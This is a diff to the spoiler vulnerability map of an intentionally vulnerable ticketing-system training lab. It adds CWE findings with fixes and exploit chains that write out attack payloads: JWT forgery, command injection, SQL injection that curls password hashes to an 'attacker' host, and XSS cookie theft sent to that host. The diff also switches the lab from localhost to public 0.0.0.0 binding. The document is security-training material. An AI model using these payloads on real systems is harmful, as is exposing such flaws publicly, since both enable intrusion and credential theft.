@@ -1,6 +1,6 @@
 # Vulnerability map (spoilers)
 
-Intentionally vulnerable. Run on localhost only. The app enforces a normal role model (user / agent / admin); the flaws below are the gaps in it.
+Intentionally vulnerable. Intended for an isolated public test environment only (listens on 0.0.0.0 by default); never use real data. The app enforces a normal role model (user / agent / admin); the flaws below are the gaps in it.
 
 Accounts: admin/admin123, agent/agent123, dave/agent456, alice/password1, bob/password2, carol/welcome1.
 Reset codes are "emailed" to the server's stdout (`[mailer] ...`). Reset data: `./itsm-lab --reset`.
@@ -39,3 +39,26 @@ Reset codes are "emailed" to the server's stdout (`[mailer] ...`). Reset data: `
 Where a class appears more than once, each entry is a different variation: SQLi is auth bypass (#1), in-band UNION (#2) and blind out-of-band (#21); path traversal is write (#16) vs read with a filter bypass (#17); IDOR is write (#3), file (#4) and record read (#5); XSS is DOM/HTML injection with a weak filter (#13) vs file-served (#14); forced browsing is login-only (#8) vs unauthenticated (#9).
 
 Not implemented: A06 (vulnerable components, no old pinned dependencies yet), XXE (Go's `encoding/xml` doesn't resolve entities), and rate limiting is absent everywhere.
+
+## Beyond the OWASP Top 10
+
+Findings below don't map cleanly onto an A01-A10 category; given as CWE instead.
+
+| # | CWE | Where | How to find it | Fix |
+|---|-----|-------|----------------|-----|
+| 29 | CWE-1004 Sensitive cookie without HttpOnly/Secure/SameSite | the `session` cookie set by `issue()` (auth.go) | `document.cookie` reads it from any page on the origin, incl. an XSS payload (#13/#14); it's also sent cross-site (feeds #23) | `HttpOnly; Secure; SameSite=Lax` |
+| 30 | CWE-330/CWE-287 Predictable API key accepted as a second auth path | `X-API-Key` header, any endpoint; key = `md5(username+email)` (register) or a near-identical scheme for seed users (db.go) | compute the key offline from a known/guessed username+email and call the API with no password at all | random server-generated keys, hash them at rest, don't derive from public identifiers |
+| 31 | CWE-203 Observable discrepancy / account enumeration | `POST /auth/register` | response differs for a taken username (`"could not create account (username may be taken)"`) vs free one; contrast with `/auth/forgot-password`, which is intentionally generic | generic response, or a uniqueness check that doesn't leak |
+| 32 | CWE-400/CWE-776 Uncontrolled resource consumption (YAML) | `POST /admin/import` (admin) | request body is read with no size cap and parsed with `yaml.v3`, which expands anchors/aliases; a small "billion laughs"-style document can exhaust CPU/memory | cap body size, disable alias expansion or use a safe loader |
+| 33 | CWE-400 Uncontrolled resource consumption (upload) | `POST /tickets/{id}/attachments` and `.../attachments/from-url` | no max size on the multipart body or the fetched response; repeat uploads or point `from-url` at a huge/slow response to fill disk or hold connections open | cap upload size, cap `from-url` response size and timeout |
+
+## Exploit chains
+
+Single findings above are each exploitable alone; these chains combine them for bigger impact. Numbers in brackets refer to the tables above.
+
+- **C1 — unauthenticated → RCE.** Register a normal account, forge a JWT with `alg:none` and `role:admin` [#10]. Use it on `GET /admin/report?template={{.Config.JWTSecret}}` [#20] to read the real signing secret. Sign a *real* HS256 admin token with that secret, then hit `POST /admin/ping` with `127.0.0.1; id` [#19] for command execution — no cracked password needed anywhere.
+- **C2 — self-service admin → blind exfiltration.** `PUT /users/{own_id}` with `"role":"admin"`, re-login [#7]. As admin, `POST /admin/import` with a YAML field containing `'); COPY (SELECT string_agg(password_md5,',') FROM users) TO PROGRAM 'curl http://attacker/?d=...'--` [#21] to exfiltrate every password hash out-of-band, since the endpoint never echoes rows or errors.
+- **C3 — stored XSS → cookie theft → admin takeover.** Submit a ticket with `<img src=x onerror=fetch('//attacker/c?'+document.cookie)>` in the description [#13] (or an uploaded `.svg` [#14]); the cookie carries no `HttpOnly` [#29], so it reads straight out. Once an agent/admin opens the ticket, replay their stolen `session` cookie against any admin endpoint — full takeover without the attacker ever learning a password.
+- **C4 — IDOR → API-key auth bypass.** `GET /users/{id}` as any logged-in user returns every user's `api_key` [#5], or it can be computed offline from username+email [#30]. Send it as `X-API-Key` on any request to act as that user, skipping JWT/password entirely — trivial if `{id}` happens to be an admin's.
+- **C5 — config leak + SSRF → direct DB access.** `GET /debug/config` (any logged-in user) [#8/#28] returns `DATABASE_URL` with the Postgres credentials. `POST /tickets/{id}/attachments/from-url` against `http://127.0.0.1:5432` [#18] confirms the DB is reachable from the app host. Connect directly with the leaked credentials (`postgres://postgres:postgres@127.0.0.1:5432/itsm`) and read/write every table, bypassing every scope check the API enforces.
+- **C6 — open redirect + CSRF → ticket tampering.** Send a victim agent a link through `GET /redirect?url=` [#27] so it appears to start on the trusted origin; it lands on an attacker page that auto-submits a `text/plain` form to `PUT /tickets/{id}` with `{"status":"resolved","assignee_id":<attacker>}` [#6, #23] using the victim's cookie (no `SameSite`, no CSRF token) — ticket reassigned without the victim noticing.
